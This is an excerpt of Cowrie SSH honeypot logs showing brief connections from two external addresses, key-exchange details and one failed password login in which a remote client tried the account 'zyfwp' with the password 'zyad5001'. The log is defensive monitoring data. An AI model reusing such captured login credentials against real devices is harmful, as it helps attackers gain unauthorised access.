+2023-11-04T22:48:12.108017Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T22:48:13.284385Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T22:48:13.620212Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'zyfwp' trying auth b'password'
+2023-11-04T22:48:13.620550Z [HoneyPotSSHTransport,714,222.103.33.79] Could not read etc/userdb.txt, default database activated
+2023-11-04T22:48:13.620720Z [HoneyPotSSHTransport,714,222.103.33.79] login attempt [b'zyfwp'/b'zyad5001'] failed
+2023-11-04T22:48:14.622514Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] b'zyfwp' failed auth b'password'
+2023-11-04T22:48:14.622741Z [cowrie.ssh.userauth.HoneyPotSSHUserAuthServer#debug] unauthorized login: ()
+2023-11-04T22:48:16.836069Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T22:48:16.836277Z [HoneyPotSSHTransport,714,222.103.33.79] Connection lost after 14 seconds
+2023-11-04T22:48:17.018360Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 222.103.33.79:61428 (172.31.40.191:22) [session: 4cf2e2a1f862]
+2023-11-04T22:48:17.769464Z [HoneyPotSSHTransport,715,222.103.33.79] Remote SSH version: SSH-2.0-OpenSSH_6.0p1 Debian-4+deb7u2
+2023-11-04T22:48:17.950703Z [HoneyPotSSHTransport,715,222.103.33.79] SSH client hassh fingerprint: 9d31b8e6c87f893d077ca6526f7c710b
+2023-11-04T22:48:17.951620Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-rsa'
+2023-11-04T22:48:17.951724Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-04T22:48:17.951813Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-ctr' b'hmac-sha1' b'none'
+2023-11-04T22:48:19.152434Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] NEW KEYS
+2023-11-04T22:48:19.157684Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] starting service b'ssh-userauth'
+2023-11-04T22:48:19.158063Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T22:48:19.158170Z [HoneyPotSSHTransport,715,222.103.33.79] Connection lost after 2 seconds
+2023-11-04T22:55:57.273517Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 101.35.241.167:55410 (172.31.40.191:22) [session: 8e2e57947a54]
+2023-11-04T22:55:57.274614Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2023-11-04T22:55:57.274722Z [HoneyPotSSHTransport,716,101.35.241.167] Connection lost after 0 seconds
